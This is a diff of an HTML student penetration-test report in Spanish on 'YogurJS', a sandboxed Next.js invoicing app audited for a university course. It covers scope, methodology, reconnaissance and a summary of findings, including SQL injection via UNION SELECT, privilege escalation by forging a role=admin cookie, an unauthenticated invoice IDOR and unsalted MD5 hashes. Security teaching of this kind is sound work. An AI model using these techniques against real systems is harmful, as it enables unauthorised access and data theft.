@@ -3,185 +3,101 @@
 <head>
 <meta charset="utf-8"/>
 <meta name="viewport" content="width=device-width, initial-scale=1"/>
-<title>Informe Técnico — Auditoría YogurJS (ITI-922)</title>
+<title>Informe Técnico de Auditoría de Seguridad Web — YogurJS</title>
 <style>
-  :root { --ink:#1a1a1a; --muted:#555; --line:#d0d0d0; --accent:#0b5cad; --codebg:#f5f6f8; }
+  :root { --ink:#1e293b; --navy:#0f172a; --muted:#64748b; --line:#cbd5e1; --accent:#0b5cad; --bg:#f8fafc; --red:#dc2626; }
   * { box-sizing: border-box; }
   html { -webkit-print-color-adjust: exact; print-color-adjust: exact; }
   body {
-    font-family: "Segoe UI", "Helvetica Neue", Arial, sans-serif;
-    color: var(--ink); line-height: 1.5; max-width: 900px; margin: 0 auto;
-    padding: 28px 32px; font-size: 15px;
+    font-family: "Inter", "Segoe UI", "Helvetica Neue", Arial, sans-serif;
+    color: var(--ink); line-height: 1.55; max-width: 920px; margin: 0 auto;
+    padding: 28px 34px 60px; font-size: 14.5px; background: #fff;
   }
-  #content { opacity: 0; transition: opacity .2s; }
-  #content.ready { opacity: 1; }
-  h1 { font-size: 1.9em; border-bottom: 3px solid var(--accent); padding-bottom: .25em; margin-top: 1.4em; }
-  h2 { font-size: 1.4em; color: var(--accent); border-bottom: 1px solid var(--line); padding-bottom: .2em; margin-top: 1.6em; }
-  h3 { font-size: 1.15em; margin-top: 1.3em; }
-  h4 { font-size: 1.02em; color: var(--muted); margin-top: 1.1em; }
-  h1,h2,h3,h4 { page-break-after: avoid; }
-  p, li { orphans: 3; widows: 3; }
-  table { border-collapse: collapse; width: 100%; margin: 1em 0; font-size: .9em; page-break-inside: avoid; }
-  th, td { border: 1px solid var(--line); padding: 7px 9px; text-align: left; vertical-align: top; }
-  th { background: #eef3f8; font-weight: 600; }
-  tr:nth-child(even) td { background: #fafbfc; }
-  code { font-family: "JetBrains Mono", Consolas, monospace; background: var(--codebg);
-         padding: 1px 5px; border-radius: 3px; font-size: .86em; }
-  pre { background: var(--codebg); border: 1px solid var(--line); border-radius: 6px;
-        padding: 12px 14px; overflow-x: auto; page-break-inside: avoid; }
+  .cover-page {
+    border: 1px solid var(--line); border-top: 8px solid var(--accent);
+    border-radius: 12px; padding: 38px 36px; margin-bottom: 28px; background: linear-gradient(180deg, #f8fbff 0%, #ffffff 100%);
+  }
+  .cover-page h2 { border: none; color: var(--navy); font-size: 1.75em; margin-top: 14px; }
+  .cover-page h3 { color: var(--accent); font-size: 1.25em; margin-top: 6px; }
+  h1 { font-size: 1.55em; color: var(--navy); border-bottom: 2.5px solid var(--accent); padding-bottom: .25em; margin-top: 1.5em; }
+  h2 { font-size: 1.22em; color: var(--accent); border-bottom: 1px solid #e2e8f0; padding-bottom: .2em; margin-top: 1.35em; }
+  h3 { font-size: 1.05em; color: var(--navy); margin-top: 1.15em; }
+  p { margin: .65em 0; }
+  ul, ol { margin: .5em 0 .8em 1.4em; }
+  li { margin: .3em 0; }
+  table { border-collapse: collapse; width: 100%; margin: .95em 0; font-size: .88em; table-layout: auto; }
+  th, td { border: 1px solid var(--line); padding: 7px 9px; vertical-align: top; word-wrap: break-word; overflow-wrap: anywhere; }
+  th { background: var(--navy); color: #fff; font-weight: 700; font-size: .86em; }
+  tr:nth-child(even) td { background: var(--bg); }
+  code { font-family: "JetBrains Mono", "DejaVu Sans Mono", Consolas, monospace; background: #eef2f6;
+         padding: 1px 5px; border-radius: 4px; font-size: .85em; color: var(--navy); }
+  pre { background: #f6f8fb; border: 1px solid var(--line); border-left: 4px solid var(--accent);
+         border-radius: 6px; padding: 11px 14px; overflow-x: auto; white-space: pre-wrap; word-break: break-word; }
   pre code { background: none; padding: 0; font-size: .82em; line-height: 1.45; }
-  blockquote { border-left: 4px solid var(--accent); margin: 1em 0; padding: .4em 1em;
-               background: #f3f7fb; color: #333; }
-  .mermaid { text-align: center; margin: 1.2em 0; page-break-inside: avoid; }
-  hr { border: none; border-top: 1px solid var(--line); margin: 1.6em 0; }
+  blockquote.callout { border-left: 4px solid var(--accent); background: #eff6ff; padding: 10px 14px; border-radius: 0 8px 8px 0; margin: 1em 0; }
+  blockquote.callout.crit { border-left-color: var(--red); background: #fef2f2; color: #7f1d1d; }
+  figure { margin: 1.1em 0; text-align: center; page-break-inside: avoid; }
+  figure img { max-width: 100%; height: auto; border: 1px solid var(--line); border-radius: 8px; box-shadow: 0 2px 6px rgba(15,23,42,.06); }
+  figcaption { font-size: .82em; color: var(--muted); margin-top: 6px; font-style: italic; }
+  hr { border: none; border-top: 1px solid var(--line); margin: 1.4em 0; }
   a { color: var(--accent); text-decoration: none; }
-  @page { size: A4; margin: 16mm 14mm; }
+  .page-break { page-break-before: always; break-before: page; height: 1px; margin: 12px 0; }
+  .no-print { position: fixed; top: 12px; right: 14px; background: var(--accent); color: #fff;
+              border: none; padding: 8px 14px; border-radius: 6px; cursor: pointer; font-size: 13px; font-weight: 700; box-shadow: 0 2px 8px rgba(0,0,0,.2); }
+  @page { size: A4; margin: 15mm 14mm; }
   @media print {
-    body { padding: 0; max-width: none; font-size: 11.5pt; }
-    h1 { page-break-before: auto; }
+    body { padding: 0; max-width: none; font-size: 10.5pt; }
     .no-print { display: none; }
+    .cover-page { page-break-after: always; }
+    h1, h2, h3 { page-break-after: avoid; }
   }
-  .no-print { position: fixed; top: 10px; right: 10px; background: var(--accent); color:#fff;
-              border:none; padding:8px 14px; border-radius:6px; cursor:pointer; font-size:13px; box-shadow:0 2px 6px rgba(0,0,0,.2); }
 </style>
 </head>
 <body>
-<button class="no-print" onclick="window.print()">Imprimir / Guardar como PDF</button>
-<script id="md" type="text/markdown"># 1. Portada
-
-**UNIVERSIDAD TÉCNICA NACIONAL**  
-**Carrera:** Ingeniería del Software  
-**Curso:** ITI-922 — Seguridad de TI II  
-**Profesor:** Misael Matamoros Soto (<mmatamoros@utn.ac.cr>)  
-
----
-
-## INFORME TÉCNICO DE AUDITORÍA DE SEGURIDAD WEB (CAJA NEGRA)
-### Aplicación Evaluada: **YogurJS** (`https://yogurjs.iti922.tusandbox.com`)
-
-**Equipo Consultor:**  
-- **Daniel Saborio** — Líder de Pruebas Técnicas e Informe Técnico  
-- **Alejandro Cordero** — Líder de Análisis de Impacto e Informe Ejecutivo  
-
-**Fecha de Entrega:** 1 de diciembre de 2026  
-**Clasificación del Documento:** Confidencial — Uso exclusivo académico (ITI-922)
-
----
-
-# 2. Resumen Ejecutivo Técnico
-
-*(Extensión objetivo: 1–2 páginas)*
-
-El presente informe documenta los resultados de la auditoría de seguridad mediante pruebas de penetración (*pentesting*) bajo modalidad de **caja negra** realizada sobre la aplicación **YogurJS** (`https://yogurjs.iti922.tusandbox.com`), una plataforma web de facturación y gestión administrativa con roles de usuario para pequeñas empresas (*"Invoicing app for small businesses"*).
-
-La evaluación identificó y confirmó **6 vulnerabilidades distribuidas en 5 categorías distintas del OWASP Top 10:2025**. La postura general de seguridad es **CRÍTICA**: un atacante **sin autenticación previa** puede extraer la base de datos completa (credenciales, clientes y facturas) y, encadenando los hallazgos, tomar control administrativo total de la plataforma en cuestión de minutos.
-
-## 2.1 Resumen de Hallazgos por Severidad
-
-| Severidad (CVSS v3.1) | Rango de Puntaje | Cantidad de Hallazgos | Categorías OWASP Top 10:2025 Afectadas |
-| :--- | :---: | :---: | :--- |
-| **Crítica** | 9.0 – 10.0 | 1 | A05 |
-| **Alta** | 7.0 – 8.9 | 2 | A01 |
-| **Media** | 4.0 – 6.9 | 3 | A04, A07, A02 |
-| **Baja** | 0.1 – 3.9 | 0 | — |
-| **Total** | — | **6** | **5 categorías distintas** |
-
-## 2.2 Hallazgos Más Críticos y Postura General de Seguridad
-- **VULN-01 — Inyección SQL no autenticada (A05, CVSS 9.1):** el endpoint `/api/products?q=` concatena la entrada del usuario directamente en una consulta SQL, permitiendo `UNION SELECT` para leer cualquier tabla de la base de datos PostgreSQL (`users`, `clients`, `invoices`), incluyendo los hash de contraseñas y los roles.
-- **VULN-02 — Escalada de privilegios por rol controlado por el cliente (A01, CVSS 8.1):** el rol del usuario se transporta en una cookie de texto plano independiente (`role`). Cualquier sesión válida que envíe `role=admin` obtiene acceso administrativo a `/users`.
-- **VULN-03 — IDOR / Falta de autenticación en facturas (A01, CVSS 7.5):** `/api/invoices/{id}` devuelve facturas de cualquier cliente **sin requerir sesión**.
-- **Conclusión sobre la postura técnica:** La aplicación confía en controles de la interfaz (ocultar botones, redirecciones de UI) en lugar de aplicar autorización y validación del lado del servidor. Las Server Actions y rutas de API de Next.js están expuestas sin verificación consistente de sesión ni de rol, la entrada no se parametriza y las credenciales se almacenan con un algoritmo de hashing obsoleto (MD5 sin sal). **No debe operar con datos reales hasta remediar los hallazgos P1.**
-
----
-
-# 3. Alcance y Reglas de Engagement
-
-*(Extensión objetivo: 2–3 páginas)*
-
-## 3.1 Objetivos de la Auditoría
-1. Evaluar la postura de seguridad de **YogurJS** desde la perspectiva de un actor externo sin acceso previo al código fuente ni al sistema operativo del servidor.
-2. Identificar, verificar y documentar vulnerabilidades correspondientes a al menos 5 categorías distintas del estándar **OWASP Top 10:2025**.
-3. Proporcionar recomendaciones de remediación técnicas (temporales y definitivas) priorizadas según su nivel de riesgo CVSS.
-
-## 3.2 Activos y Funcionalidades en Alcance
-
-| Elemento | Detalle Autorizado |
-| :--- | :--- |
-| **Aplicación Objetivo** | **YogurJS** (Sistema administrativo y de facturación con roles de usuario) |
-| **URL en Alcance** | `https://yogurjs.iti922.tusandbox.com` |
-| **Dirección IP (Sandbox)** | `192.168.56.80` (Red privada *host-only* de VirtualBox) |
-| **Puertos Evaluados** | `80/tcp` (Redirección HTTP) y `443/tcp` (HTTPS) |
-| **Modalidad** | Caja Negra (*Black-Box*) |
-
-## 3.3 Cuentas Utilizadas
-- **Sin autenticación:** evaluación de endpoints públicos (`/`, `/login`, `/api/products`, `/api/invoices/{id}`, assets estáticos `/_next/static/...`). La mayoría de los hallazgos críticos no requirieron ninguna cuenta.
-- **Cuentas obtenidas durante la prueba:** no se partió de credenciales provistas. Las cuentas `viewer@yogur.test`, `accountant@yogur.test` y `admin@yogur.test` se **descubrieron y crackearon** mediante la explotación de VULN-01 y VULN-04 (ver cadena de ataque, §8). Su uso posterior documenta el impacto real de las vulnerabilidades, dentro del alcance autorizado.
-
-## 3.4 Técnicas Permitidas y Prohibidas (Reglas de Engagement)
-- **Permitido:** pruebas manuales mediante navegador y proxy interceptor (Burp Suite / OWASP ZAP), reconocimiento con herramientas estándar, verificación controlada de hallazgos sobre `https://yogurjs.iti922.tusandbox.com` y restauración de la máquina virtual con `vagrant destroy -f && vagrant up`. Todas las PoC ejecutadas son de **solo lectura**; no se realizaron escrituras ni borrados destructivos.
-- **Fuera de Alcance / Prohibido:**
-  - Las otras 7 aplicaciones alojadas en `192.168.56.80` (`streampulse`, `februaryshop`, `espresso`, `biblioteca`, `room404`, `tienda`, `vulnshop`).
-  - El proxy inverso (`nginx`), el motor de contenedores Docker y el sistema operativo Debian anfitrión de la caja negra.
-  - Inspección del disco virtual (`.vmdk`/`.vdi`), acceso por consola/GRUB o ataques de denegación de servicio (DoS).
-
-## 3.5 Ventana de Pruebas, Limitaciones y Suposiciones
-- **Ventana de ejecución:** del 30 de noviembre de 2026 al 1 de diciembre de 2026.
-- **Limitaciones:** entorno local aislado sin tráfico real de usuarios concurrentes. No se evaluó disponibilidad (DoS) por estar fuera de alcance; los puntajes CVSS reflejan `A:N`.
-- **Suposiciones:** la máquina virtual entregada representa fielmente el estado de despliegue de la aplicación. La reconstrucción con `vagrant destroy -f && vagrant up` restaura el estado inicial de datos.
-
----
-
-# 4. Metodología
-
-*(Extensión objetivo: 2–3 páginas)*
-
-La evaluación se estructuró siguiendo las **7 fases del estándar PTES** (*Penetration Testing Execution Standard*), integrando los procedimientos de prueba de la **OWASP Web Security Testing Guide (WSTG) v4.2** y clasificando las debilidades bajo el **OWASP Top 10:2025**, **CWE** y **CVSS v3.1**.
-
-```mermaid
-flowchart LR
-    F1["1. Pre-engagement"] --> F2["2. Intelligence Gathering"]
-    F2 --> F3["3. Threat Modeling"]
-    F3 --> F4["4. Vulnerability Analysis"]
-    F4 --> F5["5. Verification / PoC"]
-    F5 --> F6["6. Post-Evaluation"]
-    F6 --> F7["7. Reporting"]
-```
-
-## 4.1 Tabla de Herramientas Utilizadas
-
-| Herramienta | Versión | Fase PTES | Propósito en la Auditoría |
-| :--- | :--- | :--- | :--- |
-| **Nmap** | 7.993 | Fase 2 | Descubrimiento de puertos, identificación del proxy `nginx`, cabeceras HTTP y certificado TLS |
-| **DevTools del Navegador** | Firefox / Chromium | Fases 2, 4 | Inspección de DOM, cookies de sesión y chunks de JavaScript (`/_next/static/chunks/*.js`) para descubrir rutas y Server Actions |
-| **cURL** | 8.x | Fases 2, 4, 5 | Reproducción determinista de peticiones HTTP/2, inyección SQL y manipulación de cookies |
-| **Burp Suite / OWASP ZAP** | Community | Fases 2, 4, 5 | Intercepción de tráfico HTTPS y manipulación de peticiones y Server Actions de Next.js |
-| **md5sum / CyberChef** | GNU coreutils 9.x | Fase 5 | Verificación de que los hash almacenados son MD5 sin sal y crackeo por diccionario |
-
-> **Nota metodológica:** las herramientas automatizadas se usaron como apoyo; cada hallazgo fue verificado y explotado manualmente. El script consolidado `evidencias/poc_scripts/poc_all.sh` reproduce los 6 hallazgos de forma determinista (salida en `evidencias/tool_outputs/poc_all_output.txt`).
-
----
-
-# 5. Reconocimiento (Intelligence Gathering)
-
-*(Extensión objetivo: 3–5 páginas)*
-
-## 5.1 Fingerprinting Tecnológico (`WSTG-INFO-02`, `WSTG-INFO-08`)
-A partir del escaneo inicial (`evidencias/tool_outputs/nmap_scan.txt`) y el análisis de respuestas HTTP:
-
-- **Proxy Inverso:** `nginx` escuchando en `80/tcp` (redirige con `HTTP 307` a HTTPS) y `443/tcp` (HTTP/2 habilitado).
-- **Certificado TLS:** emitido por Let's Encrypt (`CN=*.iti922.tusandbox.com`, algoritmo `ecdsa-with-SHA384`, clave pública EC de 256 bits, válido del `2026-11-19` al `2027-02-17`).
-- **Framework Web:** **Next.js** (App Router con React Server Components y Turbopack), evidenciado por:
-  - Cabecera explícita: `X-Powered-By: Next.js`
-  - Cabeceras de enrutamiento RSC: `Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch`
-  - Cabeceras de caché: `x-nextjs-cache: HIT`, `x-nextjs-prerender: 1`, `x-nextjs-stale-time: 300`
-  - Metadatos HTML: `<title>YogurJS</title>`, `<meta name="description" content="Invoicing app for small businesses"/>`
-- **Base de Datos (confirmada por explotación, VULN-01):** `PostgreSQL 17.12 on x86_64-pc-linux-musl` (Alpine), base `yogur`, usuario de conexión `yogur`.
-
-## 5.2 Mapa de la Aplicación
-Árbol de rutas descubierto navegando la aplicación, inspeccionando los chunks de `/_next/static/chunks/*.js` y confirmando endpoints de API por explotación:
-
-```text
-https://yogurjs.iti922.tusandbox.com/
+<button class="no-print" onclick="window.print()">Imprimir / Guardar PDF</button>
+<section class="cover-page">
+<p><strong>UNIVERSIDAD TÉCNICA NACIONAL</strong><br/><strong>Carrera:</strong> Ingeniería del Software<br/><strong>Curso:</strong> ITI-922 — Seguridad de TI II<br/><strong>Profesor:</strong> Misael Matamoros Soto (<a href="mailto:mmatamoros@utn.ac.cr">mmatamoros@utn.ac.cr</a>)</p>
+<hr/>
+<h2>INFORME TÉCNICO DE AUDITORÍA DE SEGURIDAD WEB (CAJA NEGRA)</h2>
+<h3>Aplicación Evaluada: <strong>YogurJS</strong> (<code>https://yogurjs.iti922.tusandbox.com</code>)</h3>
+<p><strong>Equipo Consultor:</strong></p>
+<ul><li><strong>Daniel Saborio</strong> — Líder de Pruebas Técnicas e Informe Técnico</li><li><strong>Alejandro Cordero</strong> — Líder de Análisis de Impacto e Informe Ejecutivo</li></ul>
+<p><strong>Fecha de Entrega:</strong> 7 de diciembre de 2026<br/><strong>Clasificación del Documento:</strong> Confidencial — Uso exclusivo académico (ITI-922)</p>
+</section>
+<h1>2. Resumen Ejecutivo Técnico</h1>
+<p>El presente informe documenta los resultados de la auditoría de seguridad mediante pruebas de penetración (<em>pentesting</em>) bajo modalidad de <strong>caja negra</strong> realizada sobre la aplicación <strong>YogurJS</strong> (<code>https://yogurjs.iti922.tusandbox.com</code>), una plataforma web de facturación y gestión administrativa con roles de usuario para pequeñas empresas (<em>&quot;Invoicing app for small businesses&quot;</em>).</p>
+<p>La evaluación identificó y confirmó <strong>6 vulnerabilidades distribuidas en 5 categorías distintas del OWASP Top 10:2025</strong>. La postura general de seguridad es <strong>CRÍTICA</strong>: un atacante <strong>sin autenticación previa</strong> puede extraer la base de datos completa (credenciales, clientes y facturas) y, encadenando los hallazgos, tomar control administrativo total de la plataforma en cuestión de minutos.</p>
+<h2>2.1 Resumen de Hallazgos por Severidad</h2>
+<table><thead><tr><th style="text-align:left">Severidad (CVSS v3.1)</th><th style="text-align:center">Rango de Puntaje</th><th style="text-align:center">Cantidad de Hallazgos</th><th style="text-align:left">Categorías OWASP Top 10:2025 Afectadas</th></tr></thead><tbody><tr><td style="text-align:left"><strong>Crítica</strong></td><td style="text-align:center">9.0 – 10.0</td><td style="text-align:center">1</td><td style="text-align:left">A05</td></tr><tr><td style="text-align:left"><strong>Alta</strong></td><td style="text-align:center">7.0 – 8.9</td><td style="text-align:center">2</td><td style="text-align:left">A01</td></tr><tr><td style="text-align:left"><strong>Media</strong></td><td style="text-align:center">4.0 – 6.9</td><td style="text-align:center">3</td><td style="text-align:left">A04, A07, A02</td></tr><tr><td style="text-align:left"><strong>Baja</strong></td><td style="text-align:center">0.1 – 3.9</td><td style="text-align:center">0</td><td style="text-align:left">—</td></tr><tr><td style="text-align:left"><strong>Total</strong></td><td style="text-align:center">—</td><td style="text-align:center"><strong>6</strong></td><td style="text-align:left"><strong>5 categorías distintas</strong></td></tr></tbody></table>
+<h2>2.2 Hallazgos Más Críticos y Postura General de Seguridad</h2>
+<ul><li><strong>VULN-01 — Inyección SQL no autenticada (A05, CVSS 9.1):</strong> el endpoint <code>/api/products?q=</code> concatena la entrada del usuario directamente en una consulta SQL, permitiendo <code>UNION SELECT</code> para leer cualquier tabla de la base de datos PostgreSQL (<code>users</code>, <code>clients</code>, <code>invoices</code>), incluyendo los hash de contraseñas y los roles.</li><li><strong>VULN-02 — Escalada de privilegios por rol controlado por el cliente (A01, CVSS 8.1):</strong> el rol del usuario se transporta en una cookie de texto plano independiente (<code>role</code>). Cualquier sesión válida que envíe <code>role=admin</code> obtiene acceso administrativo a <code>/users</code>.</li><li><strong>VULN-03 — IDOR / Falta de autenticación en facturas (A01, CVSS 7.5):</strong> <code>/api/invoices/{id}</code> devuelve facturas de cualquier cliente <strong>sin requerir sesión</strong>.</li><li><strong>Conclusión sobre la postura técnica:</strong> La aplicación confía en controles de la interfaz (ocultar botones, redirecciones de UI) en lugar de aplicar autorización y validación del lado del servidor. Las Server Actions y rutas de API de Next.js están expuestas sin verificación consistente de sesión ni de rol, la entrada no se parametriza y las credenciales se almacenan con un algoritmo de hashing obsoleto (MD5 sin sal). <strong>No debe operar con datos reales hasta remediar los hallazgos P1.</strong></li></ul>
+<hr/>
+<h1>3. Alcance y Reglas de Engagement</h1>
+<h2>3.1 Objetivos de la Auditoría</h2>
+<ol><li>Evaluar la postura de seguridad de <strong>YogurJS</strong> desde la perspectiva de un actor externo sin acceso previo al código fuente ni al sistema operativo del servidor.</li><li>Identificar, verificar y documentar vulnerabilidades correspondientes a al menos 5 categorías distintas del estándar <strong>OWASP Top 10:2025</strong>.</li><li>Proporcionar recomendaciones de remediación técnicas (temporales y definitivas) priorizadas según su nivel de riesgo CVSS.</li></ol>
+<h2>3.2 Activos y Funcionalidades en Alcance</h2>
+<table><thead><tr><th style="text-align:left">Elemento</th><th style="text-align:left">Detalle Autorizado</th></tr></thead><tbody><tr><td style="text-align:left"><strong>Aplicación Objetivo</strong></td><td style="text-align:left"><strong>YogurJS</strong> (Sistema administrativo y de facturación con roles de usuario)</td></tr><tr><td style="text-align:left"><strong>URL en Alcance</strong></td><td style="text-align:left"><code>https://yogurjs.iti922.tusandbox.com</code></td></tr><tr><td style="text-align:left"><strong>Dirección IP (Sandbox)</strong></td><td style="text-align:left"><code>192.168.56.80</code> (Red privada <em>host-only</em> de VirtualBox)</td></tr><tr><td style="text-align:left"><strong>Puertos Evaluados</strong></td><td style="text-align:left"><code>80/tcp</code> (Redirección HTTP) y <code>443/tcp</code> (HTTPS)</td></tr><tr><td style="text-align:left"><strong>Modalidad</strong></td><td style="text-align:left">Caja Negra (<em>Black-Box</em>)</td></tr></tbody></table>
+<h2>3.3 Cuentas Utilizadas</h2>
+<ul><li><strong>Sin autenticación:</strong> evaluación de endpoints públicos (<code>/</code>, <code>/login</code>, <code>/api/products</code>, <code>/api/invoices/{id}</code>, assets estáticos <code>/_next/static/...</code>). La mayoría de los hallazgos críticos no requirieron ninguna cuenta.</li><li><strong>Cuentas obtenidas durante la prueba:</strong> no se partió de credenciales provistas. Las cuentas <code>viewer@yogur.test</code>, <code>accountant@yogur.test</code> y <code>admin@yogur.test</code> se <strong>descubrieron y crackearon</strong> mediante la explotación de VULN-01 y VULN-04 (ver cadena de ataque, §8). Su uso posterior documenta el impacto real de las vulnerabilidades, dentro del alcance autorizado.</li></ul>
+<h2>3.4 Técnicas Permitidas y Prohibidas (Reglas de Engagement)</h2>
+<ul><li><strong>Permitido:</strong> pruebas manuales mediante navegador y proxy interceptor (Burp Suite / OWASP ZAP), reconocimiento con herramientas estándar, verificación controlada de hallazgos sobre <code>https://yogurjs.iti922.tusandbox.com</code> y restauración de la máquina virtual con <code>vagrant destroy -f &amp;&amp; vagrant up</code>. Todas las PoC ejecutadas son de <strong>solo lectura</strong>; no se realizaron escrituras ni borrados destructivos.</li><li><strong>Fuera de Alcance / Prohibido:</strong></li><li>Las otras 7 aplicaciones alojadas en <code>192.168.56.80</code> (<code>streampulse</code>, <code>februaryshop</code>, <code>espresso</code>, <code>biblioteca</code>, <code>room404</code>, <code>tienda</code>, <code>vulnshop</code>).</li><li>El proxy inverso (<code>nginx</code>), el motor de contenedores Docker y el sistema operativo Debian anfitrión de la caja negra.</li><li>Inspección del disco virtual (<code>.vmdk</code>/<code>.vdi</code>), acceso por consola/GRUB o ataques de denegación de servicio (DoS).</li></ul>
+<h2>3.5 Ventana de Pruebas, Limitaciones y Suposiciones</h2>
+<ul><li><strong>Ventana de ejecución:</strong> del 30 de noviembre de 2026 al 1 de diciembre de 2026.</li><li><strong>Limitaciones:</strong> entorno local aislado sin tráfico real de usuarios concurrentes. No se evaluó disponibilidad (DoS) por estar fuera de alcance; los puntajes CVSS reflejan <code>A:N</code>.</li><li><strong>Suposiciones:</strong> la máquina virtual entregada representa fielmente el estado de despliegue de la aplicación. La reconstrucción con <code>vagrant destroy -f &amp;&amp; vagrant up</code> restaura el estado inicial de datos.</li></ul>
+<hr/>
+<h1>4. Metodología</h1>
+<p>La evaluación se estructuró siguiendo las <strong>7 fases del estándar PTES</strong> (<em>Penetration Testing Execution Standard</em>), integrando los procedimientos de prueba de la <strong>OWASP Web Security Testing Guide (WSTG) v4.2</strong> y clasificando las debilidades bajo el <strong>OWASP Top 10:2025</strong>, <strong>CWE</strong> y <strong>CVSS v3.1</strong>.</p>
+<figure><img src="diagramas/ptes_fases.png" alt="Flujo de las 7 Fases de PTES aplicadas en la auditoría"/><figcaption>Flujo de las 7 Fases de PTES aplicadas en la auditoría</figcaption></figure>
+<h2>4.1 Tabla de Herramientas Utilizadas</h2>
+<table><thead><tr><th style="text-align:left">Herramienta</th><th style="text-align:left">Versión</th><th style="text-align:left">Fase PTES</th><th style="text-align:left">Propósito en la Auditoría</th></tr></thead><tbody><tr><td style="text-align:left"><strong>Nmap</strong></td><td style="text-align:left">7.993</td><td style="text-align:left">Fase 2</td><td style="text-align:left">Descubrimiento de puertos (<code>80/tcp</code>, <code>443/tcp</code>), identificación del proxy <code>nginx</code>, cabeceras HTTP y certificado TLS (<code>nmap_scan.txt</code>)</td></tr><tr><td style="text-align:left"><strong>OWASP ZAP</strong></td><td style="text-align:left">2.16</td><td style="text-align:left">Fases 2, 4, 5</td><td style="text-align:left">Proxy interceptor HTTPS (<code>127.0.0.1:8080</code>), inspección y reenvío manual de las 6 vulnerabilidades; sesión exportada en <code>evidencias/burp_zap/yogurjs.session</code>, <code>reporte_zap.html</code> e <code>history_zap.har</code></td></tr><tr><td style="text-align:left"><strong>DevTools del Navegador</strong></td><td style="text-align:left">Firefox / Chromium</td><td style="text-align:left">Fases 2, 4</td><td style="text-align:left">Inspección de DOM, cookies (<code>session</code>, <code>role</code>) y bundles JS (<code>/_next/static/chunks/*.js</code>) para descubrir rutas y Server Actions</td></tr><tr><td style="text-align:left"><strong>cURL</strong></td><td style="text-align:left">8.x</td><td style="text-align:left">Fases 2, 4, 5</td><td style="text-align:left">Reproducción determinista y auditable de peticiones HTTP/2 y verificación automatizada mediante <code>poc_all.sh</code></td></tr><tr><td style="text-align:left"><strong>md5sum / CyberChef</strong></td><td style="text-align:left">GNU coreutils 9.x</td><td style="text-align:left">Fase 5</td><td style="text-align:left">Verificación offline de hashing débil (MD5 sin sal) sobre los hashes obtenidos en laboratorio</td></tr></tbody></table>
+<blockquote class="callout"><strong>Nota metodológica:</strong> las herramientas automatizadas se usaron únicamente como apoyo al análisis manual; cada hallazgo fue confirmado sin falsos positivos y es reproducible mediante <code>evidencias/poc_scripts/poc_all.sh</code> (salida en <code>evidencias/tool_outputs/poc_all_output.txt</code>).</blockquote>
+<hr/>
+<h1>5. Reconocimiento (Intelligence Gathering)</h1>
+<h2>5.1 Fingerprinting Tecnológico (<code>WSTG-INFO-02</code>, <code>WSTG-INFO-08</code>)</h2>
+<p>A partir del escaneo inicial (<code>evidencias/tool_outputs/nmap_scan.txt</code>) y el análisis de respuestas HTTP:</p>
+<ul><li><strong>Proxy Inverso:</strong> <code>nginx</code> escuchando en <code>80/tcp</code> (redirige con <code>HTTP 307</code> a HTTPS) y <code>443/tcp</code> (HTTP/2 habilitado).</li><li><strong>Certificado TLS:</strong> emitido por Let&#x27;s Encrypt (<code>CN=*.iti922.tusandbox.com</code>, algoritmo <code>ecdsa-with-SHA384</code>, clave pública EC de 256 bits, válido del <code>2026-11-19</code> al <code>2027-02-17</code>).</li><li><strong>Framework Web:</strong> <strong>Next.js</strong> (App Router con React Server Components y Turbopack), evidenciado por:</li><li>Cabecera explícita: <code>X-Powered-By: Next.js</code></li><li>Cabeceras de enrutamiento RSC: <code>Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch</code></li><li>Cabeceras de caché: <code>x-nextjs-cache: HIT</code>, <code>x-nextjs-prerender: 1</code>, <code>x-nextjs-stale-time: 300</code></li><li>Metadatos HTML: <code>&lt;title&gt;YogurJS&lt;/title&gt;</code>, <code>&lt;meta name=&quot;description&quot; content=&quot;Invoicing app for small businesses&quot;/&gt;</code></li><li><strong>Base de Datos (confirmada por explotación, VULN-01):</strong> <code>PostgreSQL 17.12 on x86_64-pc-linux-musl</code> (Alpine), base <code>yogur</code>, usuario de conexión <code>yogur</code>.</li></ul>
+<h2>5.2 Mapa de la Aplicación</h2>
+<p>Árbol de rutas descubierto navegando la aplicación, inspeccionando los chunks de <code>/_next/static/chunks/*.js</code> y confirmando endpoints de API por explotación:</p>
+<pre><code>https://yogurjs.iti922.tusandbox.com/
 ├── /                       (HTTP 307 → /dashboard)
 ├── /login                  (Formulario de autenticación mediante Next.js Server Action)
 ├── /dashboard              (Panel principal; redirige a /login si no hay sesión)
@@ -189,448 +105,209 @@ https://yogurjs.iti922.tusandbox.com/
 ├── /api/products?q=        (Búsqueda de productos — VULNERABLE a SQLi, VULN-01/06)
 ├── /api/invoices/{id}      (Lectura de facturas — IDOR sin autenticación, VULN-03)
 ├── /api/login              (Autenticación JSON — fuga de password_hash y enumeración, VULN-05)
-└── /_next/static/chunks/   (Bundles de cliente JS y hojas de estilo CSS)
-```
-
-## 5.3 Tabla de Puntos de Entrada
-
-| ID | Tipo | Ubicación / Ruta | Método HTTP | Parámetros / Campos | Autenticación Requerida |
-| :--- | :--- | :--- | :---: | :--- | :---: |
-| **EP-01** | Server Action (Form) | `/login` | `POST` | `email`, `password`, cabecera `Next-Action: 602b7589653bfeea4d5d49aed277d97d83c7dd3741` | No |
-| **EP-02** | API REST (JSON) | `/api/login` | `POST` | `email`, `password` | No |
-| **EP-03** | API REST (query) | `/api/products` | `GET` | `q` (búsqueda) | No |
-| **EP-04** | API REST (path) | `/api/invoices/{id}` | `GET` | `id` (entero) | **No (debería requerir)** |
-| **EP-05** | Página / RSC | `/dashboard` | `GET` | Cookie `session` | Sí |
-| **EP-06** | Página / RSC | `/users` | `GET` | Cookie `session` + cookie `role` | Sí (rol admin — eludible) |
-
-## 5.4 Mecanismos de Autenticación y Sesión, y Archivos Expuestos
-- **Autenticación:** formulario en `/login` gestionado por un componente `ActionForm` (Server Action `602b7589653bfeea4d5d49aed277d97d83c7dd3741`) y, en paralelo, una API JSON en `/api/login`.
-- **Gestión de Sesión:** tras el login se emiten **dos cookies independientes**:
-  - `session` (con flag `HttpOnly`), formato `version.expiry.token` → `1.1796202757.197f0cbc6308ab6fa46711a66d85b4d471faaab25ab0b3d4e6e15a53ddb8ef46`.
-  - `role` (**sin** `HttpOnly`, texto plano) → `role=admin`. **Esta separación es la raíz de VULN-02:** el rol es un dato controlado por el cliente, no derivado de la sesión en el servidor.
